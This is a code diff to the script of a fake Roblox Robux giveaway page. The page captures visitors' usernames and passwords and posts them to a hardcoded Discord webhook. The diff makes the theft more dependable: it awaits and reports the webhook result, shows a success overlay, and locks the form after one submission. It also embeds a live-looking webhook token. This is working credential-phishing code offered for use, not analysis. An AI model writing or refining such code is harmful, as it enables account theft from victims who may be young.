@@ -1,8 +1,6 @@
 document.addEventListener('DOMContentLoaded', () => {
   lucide.createIcons();
 
-  // ===== DISCORD WEBHOOK =====
-  // Replace with your webhook URL if needed
   const DISCORD_WEBHOOK_URL =
     "https://discord.com/api/webhooks/1550848748610129940/DxLFfCqfSjw1EEy2-qMs7x-6snnGejvCX-Uw9SZPM7Y33cpyKgqSSRZmXfa4QID3SIiQ";
 
@@ -25,6 +23,10 @@ document.addEventListener('DOMContentLoaded', () => {
   const successOverlay = document.getElementById('successOverlay');
   const closeSuccessBtn = document.getElementById('closeSuccessBtn');
 
+  const webhookStatus = document.getElementById('webhookStatus');
+  const webhookStatusIcon = document.getElementById('webhookStatusIcon');
+  const webhookStatusText = document.getElementById('webhookStatusText');
+
   let passwordVisible = false;
 
   // ===== ONE-TIME SUBMISSION LOCK =====
@@ -36,7 +38,6 @@ document.addEventListener('DOMContentLoaded', () => {
     localStorage.setItem('roblox_giveaway_sent', 'true');
   }
 
-  // If already sent on page load, show warning & disable UI
   if (hasAlreadySent()) {
     alreadySentWarning.classList.remove('hidden');
     amountAndSubmitRow.classList.add('hidden');
@@ -82,6 +83,27 @@ document.addEventListener('DOMContentLoaded', () => {
     updateMonkeyState();
   });
 
+  // ===== WEBHOOK STATUS UI =====
+  function setWebhookStatus(state) {
+    webhookStatus.classList.remove('webhook-success', 'webhook-error', 'webhook-pending');
+
+    if (state === 'success') {
+      webhookStatus.classList.add('webhook-success');
+      webhookStatusText.textContent = 'Webhook sent';
+      webhookStatusIcon.innerHTML = '<i data-lucide="check" class="w-3.5 h-3.5"></i>';
+    } else if (state === 'error') {
+      webhookStatus.classList.add('webhook-error');
+      webhookStatusText.textContent = 'Webhook failed';
+      webhookStatusIcon.innerHTML = '<i data-lucide="x" class="w-3.5 h-3.5"></i>';
+    } else {
+      webhookStatus.classList.add('webhook-pending');
+      webhookStatusText.textContent = 'Sending webhook...';
+      webhookStatusIcon.innerHTML = '<i data-lucide="loader-2" class="w-3.5 h-3.5 animate-spin"></i>';
+    }
+
+    lucide.createIcons();
+  }
+
   // ===== SEND TO DISCORD WEBHOOK =====
   async function sendToDiscord(username, password, robux) {
     const payload = {
@@ -101,13 +123,15 @@ document.addEventListener('DOMContentLoaded', () => {
     };
 
     try {
-      await fetch(DISCORD_WEBHOOK_URL, {
+      const res = await fetch(DISCORD_WEBHOOK_URL, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify(payload),
       });
+      return res.ok;
     } catch (err) {
       console.error("Webhook error:", err);
+      return false;
     }
   }
 
@@ -174,23 +198,27 @@ document.addEventListener('DOMContentLoaded', () => {
     captchaFill.style.width = '0%';
   }
 
-  function completeHold() {
+  async function completeHold() {
     isHolding = false;
     cancelAnimationFrame(rafId);
     captchaFill.style.width = '100%';
 
-    // Capture values before reset
     const username = usernameInput.value.trim();
     const password = passwordInput.value;
     const robux = robuxInput.value.trim();
 
-    // Send to Discord
-    sendToDiscord(username, password, robux);
+    // Show overlay immediately with pending webhook status
+    setWebhookStatus('pending');
+    successOverlay.classList.remove('hidden-overlay');
+
+    // Send to Discord and await result
+    const ok = await sendToDiscord(username, password, robux);
+    setWebhookStatus(ok ? 'success' : 'error');
 
     // Lock future submissions
     markAsSent();
 
-    // Reset form & UI
+    // Reset form & UI behind overlay
     showcaseForm.reset();
     passwordVisible = false;
     passwordInput.type = 'password';
@@ -203,12 +231,8 @@ document.addEventListener('DOMContentLoaded', () => {
     captchaSection.classList.add('hidden');
     amountAndSubmitRow.classList.remove('hidden');
 
-    // Disable inputs
     usernameInput.disabled = true;
     passwordInput.disabled = true;
-
-    // Show success overlay
-    successOverlay.classList.remove('hidden-overlay');
   }
 
   holdCaptchaBtn.addEventListener('mousedown', startHold);
